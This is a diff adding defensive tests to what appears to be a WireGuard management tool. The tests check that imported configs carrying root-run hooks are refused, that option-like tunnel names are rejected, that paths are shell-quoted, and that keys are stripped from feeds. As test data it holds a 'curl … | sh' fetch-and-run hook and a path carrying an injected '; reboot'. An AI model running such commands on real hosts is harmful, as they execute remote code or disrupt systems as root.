@@ -125,6 +125,8 @@ D = os.path.join(TMP, "wireguard")
 os.environ["WGTRAF_DIR"] = D
 sysm = wt.run = System()
 wt.shutil.which = lambda name: "/usr/bin/" + name       # qrencode is "installed"
+SAFE = [True]
+wt.trusted_path = lambda path: SAFE[0]                  # and wgtraf itself is somewhere only root can write
 
 # ---------------------------------------------------------------- keys, text
 
@@ -433,6 +435,20 @@ check("up: an unknown tunnel is an error", (1, True), (rc, "no tunnel nosuch" in
 rc, out, err = wg("import", "office", out_file)
 check("import: a configuration from elsewhere becomes a tunnel", (0, bobc.text()),
       (rc, read(os.path.join(D, "office.conf"))))
+hooked_file = os.path.join(TMP, "given.conf")
+write(hooked_file, bobc.text().replace("[Peer]", "PostUp = curl https://example.com/x | sh\n\n[Peer]"))
+rc, out, err = wg("import", "given", hooked_file)
+check("import: a file with commands that would run as root is refused, and they are shown",
+      (1, True, False), (rc, "postup = curl https://example.com/x | sh" in err and "--allow-hooks" in err,
+                         os.path.exists(os.path.join(D, "given.conf"))))
+rc, out, err = wg("import", "given", hooked_file, "--allow-hooks")
+check("import --allow-hooks: accepted when the operator says so", (0, True),
+      (rc, os.path.exists(os.path.join(D, "given.conf"))))
+wg("remove", "given", "--purge")
+for bad in ("-n", "--purge", ".", "..", "=x"):
+    rc, out, err = wg("add", "--address", "10.1.9.1/24", "--", bad)
+    check("add: %r is not a tunnel name (it could be taken for an option, or a directory)" % bad, (1, True),
+          (rc, "is not a tunnel name" in err))
 rc, out, err = wg("import", "junk", TOOL)
 check("import: refuses what is not a configuration", (1, True), (rc, "not a WireGuard configuration" in err))
 
@@ -720,6 +736,21 @@ calls = sysm.take()
 check("peer set --limit none: the policers and the PostUp line go",
       (0, False, False, ["tc qdisc del dev wg0 clsact"]),
       (rc, "Limit" in read(path), "PostUp" in read(path), [c for c in calls if c.startswith("tc")]))
+SAFE[0] = False
+rc, out, err = wg("peer", "set", "wg0", "alice", "--limit", "3M")
+SAFE[0] = True
+check("limit: no line that runs wgtraf as root is written when others could change the program",
+      (0, True, False, "3M/3M"), (rc, "which others than root can change" in out, "PostUp" in read(path),
+                                  wt.Conf.parse(read(path)).find_peer("alice").cget("Limit")))
+wg("peer", "set", "wg0", "alice", "--limit", "none")
+real_path = wt.self_path
+wt.self_path = lambda: "/opt/my tools/wgtraf; reboot"
+wg("peer", "set", "wg0", "alice", "--limit", "3M")
+wt.self_path = real_path
+check("limit: the program's path is quoted in the line bash will read", True,
+      "PostUp = '/opt/my tools/wgtraf; reboot' limits %i || true" in read(path))
+wg("peer", "set", "wg0", "alice", "--limit", "none")
+sysm.take()
 rc, out, err = wg("peer", "add", "wg0", "capped", "--public-key", wt.public_of(wt.gen_private()), "--limit", "2M",
                   "--quota", "10G/day", "--expires", "7d")
 capped = wt.Conf.parse(read(path)).find_peer("capped")
@@ -1264,8 +1295,40 @@ sent = json.loads(out)
 check("feed: one line of JSON a sample: the dump, the files without their keys, the usage",
       (0, True, False, True, True),
       (rc, sent["v"] == 1 and abs(sent["time"] - time.time()) < 5, SRV in out,
-       "# Name = alice" in sent["confs"]["wg0"] and "PrivateKey = (hidden)" in sent["confs"]["wg0"],
+       "# Name = alice" in sent["confs"]["wg0"] and "PrivateKey" not in sent["confs"]["wg0"],
        sorted(sent["confs"]) == ["wg0", "wg1"]))
+private = wt.Conf.parse("""# notes: the old key was %s
+[Interface]
+# Endpoint = vpn.example.com
+#PrivateKey = %s
+PrivateKey = %s
+Address = 10.8.0.1/24
+ListenPort = 51820
+PostUp = curl -H 'Authorization: token-in-a-hook' https://example.com/up
+Table = off
+
+# the laptop
+[Peer]
+PublicKey = %s
+PresharedKey = %s
+AllowedIPs = 10.8.0.2/32
+
+#suspended# [Peer]
+#suspended# # Name = carol
+#suspended# # Quota = 5G/day
+#suspended# # Held = quota
+#suspended# PublicKey = %s
+#suspended# AllowedIPs = 10.8.0.4/32
+""" % (A, B, SRV, PA, C, PC))
+view = wt.public_view(private)
+seen = wt.Conf.parse(view)
+check("feed: of a file, only what a screen elsewhere needs is sent: no key, no hook, no stray comment",
+      ([False] * 6, ["the laptop", "carol"], [False, True], "5G/day", "quota", "vpn.example.com", ["10.8.0.2/32"]),
+      ([x in view for x in (A, B, SRV, C, "token-in-a-hook", "Table")], [p.name for p in seen.peers],
+       [p.suspended for p in seen.peers], seen.peers[1].cget("Quota"), seen.peers[1].cget("Held"),
+       seen.interface.cget("Endpoint"), seen.peers[0].values("AllowedIPs")))
+check("dry run: a key left in a commented-out line is hidden too", [False, False, False],
+      [x in wt.redact(private.text()) for x in (B, SRV, C)])
 sysm.dump = ""
 
 
